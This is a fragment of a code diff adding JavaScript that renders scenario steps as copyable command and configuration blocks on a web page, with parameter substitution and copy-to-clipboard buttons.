+          const rawId = `cmd-${si}-${stepi}-${Math.random().toString(36).substr(2,5)}`;
+          html += `<div class="cmd-block">${cmd.note?`<div class="label">${escHtml(cmd.note)}</div>`:''}`;
+          html += `<div class="cmd" data-raw="${escHtml(cmd.c)}" id="${rawId}">${substitute(cmd.c)}</div>`;
+          html += `<button class="copy-btn" onclick="copyCmd('${rawId}','${escHtml(cmd.c)}')">Copy</button></div>`;
+        });
+      }
+      if(step.conf){
+        const confId = `conf-${si}-${stepi}`;
+        html += `<div class="cmd-block"><div class="conf-block" id="${confId}" data-raw="${escHtml(step.conf)}">${substitute(step.conf)}</div>`;
+        html += `<button class="copy-btn" onclick="copyConf('${confId}','${escHtml(step.conf)}')">Copy</button></div>`;
+      }
+      html += '</div></div>';
+    });
+    div.innerHTML = html;
+    container.appendChild(div);
+  });
+}
+
+function copyCmd(elId, rawTemplate){
+  const text = getRawText(rawTemplate.replace(/&amp;/g,'&').replace(/&lt;/g,'<').replace(/&gt;/g,'>'));
+  navigator.clipboard.writeText(text).then(()=>{
+    const btn = document.querySelector(`#${elId}`).parentElement.querySelector('.copy-btn');
+    btn.textContent = 'Copied!';
+    setTimeout(()=> btn.textContent='Copy', 1500);
+  });
+}
+function copyConf(elId, rawTemplate){
+  const text = getRawText(rawTemplate.replace(/&amp;/g,'&').replace(/&lt;/g,'<').replace(/&gt;/g,'>'));
+  navigator.clipboard.writeText(text).then(()=>{
+    const btn = document.querySelector(`#${elId}`).parentElement.querySelector('.copy-btn');
+    btn.textContent = 'Copied!';
+    setTimeout(()=> btn.textContent='Copy', 1500);
+  });
+}
+
+// Re-render commands when params change
+document.getElementById('params').addEventListener('input', ()=>{
+  document.querySelectorAll('.cmd').forEach(el=>{
+    const raw = el.getAttribute('data-raw');
+    if(raw) el.innerHTML = substitute(raw.replace(/&amp;/g,'&').replace(/&lt;/g,'<').replace(/&gt;/g,'>'));
+  });
+  document.querySelectorAll('.conf-block').forEach(el=>{
+    const raw = el.getAttribute('data-raw');
+    if(raw) el.innerHTML = substitute(raw.replace(/&amp;/g,'&').replace(/&lt;/g,'<').replace(/&gt;/g,'>'));
+  });
+});
+
+renderNav();
+renderAll();
+showScenario(0);
+</script>
+</body>
+</html>
